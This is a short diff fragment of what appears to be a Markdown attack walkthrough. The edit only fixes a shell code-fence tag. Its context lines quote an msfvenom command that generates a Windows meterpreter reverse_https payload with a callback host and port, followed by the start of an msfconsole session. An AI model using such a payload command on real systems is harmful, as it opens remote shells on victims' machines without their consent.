@@ -31,8 +31,7 @@ msfvenom -p windows/x64/meterpreter/reverse_https LHOST=10.0.17.34 LPORT=12002 -
 
 <img width="907" height="380" alt="image" src="https://github.com/user-attachments/assets/50ebd82c-993b-4e3e-9ceb-b4705b0a7b19" />
 
-```
-shell
+```shell
 
 msfconsole
 
